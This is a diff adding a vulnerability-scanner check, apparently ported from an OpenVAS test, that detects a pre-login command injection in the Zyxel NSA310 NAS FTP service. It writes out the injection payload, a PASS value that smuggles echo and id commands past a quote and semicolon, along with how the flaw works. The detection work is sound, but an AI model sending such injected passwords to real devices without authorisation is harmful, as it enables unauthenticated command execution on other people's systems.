@@ -1,0 +1,125 @@
+# Zyxel NSA310 (V4.70(AFK.1)) — command injection through the FTP PASS command
+#
+# The Pure-FTPd service of the Zyxel NSA310 NAS passes the password given with PASS to a shell
+# command line (its authentication helper): a password starting with a quote and a semicolon runs
+# commands as the FTP daemon user, before any login. No CVE is assigned.
+#
+# Detection (QoD 97): the FTP greeting must name Pure-FTPd; a second session sends
+#   USER '
+#   PASS '; echo NOCTIS<random>$((A+B)); id;
+# The server must ask for a password after USER, and the PASS reply must carry NOCTIS<random><A+B>,
+# which only a shell evaluating the password can print. A server that merely repeats what it received
+# shows the unexpanded $((A+B)) text, never the sum. When the shell has no arithmetic expansion, the
+# output of id (uid=N(...) gid=N) is accepted at QoD 75, as the NVT does. Nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_zyxel_nsa310_rce_03_16.nasl (GPL-2.0-only).
+# Improvement over the NVT: a per-run computed marker in addition to the generic id regex.
+uid: 9fa2176a-ca9d-4671-bbba-4f4214e4c0f3
+name: "Zyxel NSA310 FTP PASS command injection"
+description: |
+  Detects the command injection in the FTP service of the Zyxel NSA310 NAS (firmware V4.70(AFK.1)),
+  where the password sent with PASS reaches a shell without being escaped.
+
+  The test first checks that the FTP greeting names Pure-FTPd. A second session then sends USER with
+  a single quote and PASS with a quote, a semicolon and an echo of a random marker with a shell
+  arithmetic expansion of two random numbers, followed by id. The vulnerability is reported when the
+  reply contains the marker with the computed sum (QoD 97), or, for shells without arithmetic
+  expansion, the output of id (QoD 75). No login succeeds and nothing is written on the device.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [zyxel, nsa310, nas, pure-ftpd, ftp, command-injection, rce, intrusive]
+services: [ftp]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2016/gb_zyxel_nsa310_rce_03_16.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 900000);
+      let b = rand_int(100000, 900000);
+      let marker = "NOCTIS" + rand_hex(4);
+      #{ cmd: "echo " + marker + "$((" + a.to_string() + "+" + b.to_string() + "))",
+         token: marker + (a + b).to_string() }
+    store_as: q
+
+  - id: init-greet
+    action: set_var
+    var_name: greet
+    var_value: {connected: false, banner: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {connected: false, responses: [], transcript: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {arith: false, idout: false}
+
+  - id: greeting
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: true
+    timeout_secs: 10
+    commands:
+      - "QUIT"
+    store_as: greet
+
+  - id: inject
+    action: tcp_dialogue
+    port: "{{port}}"
+    condition: 'greet.connected == true && type_of(greet.banner) == "string" && stridx(greet.banner, "Pure-FTPd") >= 0'
+    read_banner: true
+    timeout_secs: 10
+    commands:
+      - "USER '"
+      - "PASS '; {{q.cmd}}; id;"
+      - "QUIT"
+    store_as: inj
+
+  # The USER reply must ask for a password (what the NVT requires before sending PASS), and the PASS
+  # reply (second one) is what is searched.
+  - id: check
+    action: script
+    condition: 'inj.connected == true && type_of(inj.responses) == "array" && inj.responses.len() >= 2'
+    store_as: res
+    code: |
+      let asked = type_of(inj.responses[0]) == "string" && stridx(inj.responses[0], "assword") >= 0;
+      let pr = if type_of(inj.responses[1]) == "string" { inj.responses[1] } else { "" };
+      #{ arith: asked && stridx(pr, q.token) >= 0,
+         idout: asked && ereg("uid=[0-9]+.*gid=[0-9]+", pr) }
+
+  - id: report-arith
+    action: match
+    source: res.arith
+    pattern: "^true$"
+    condition: "res.arith == true"
+    on_match:
+      finding:
+        title: "Zyxel NSA310 FTP PASS command injection"
+        description: "The FTP service of this device ran a command carried in the password sent with PASS: an echo of a random marker with a shell arithmetic expansion of two random numbers came back with their sum, so an attacker can run commands on the NAS before any login."
+        remediation: "Install the vendor firmware update that fixes the FTP service, disable FTP, and restrict the NAS to trusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "PASS '; {{q.cmd}}; id; was answered with the computed token {{q.token}}"
+      stop: true
+
+  - id: report-id
+    action: match
+    source: res.idout
+    pattern: "^true$"
+    condition: "res.idout == true"
+    on_match:
+      finding:
+        title: "Zyxel NSA310 FTP PASS command injection"
+        description: "The FTP service of this device ran the id command carried in the password sent with PASS and returned its output, so an attacker can run commands on the NAS before any login."
+        remediation: "Install the vendor firmware update that fixes the FTP service, disable FTP, and restrict the NAS to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "PASS '; <echo>; id; was answered with the output of id"
+      stop: true
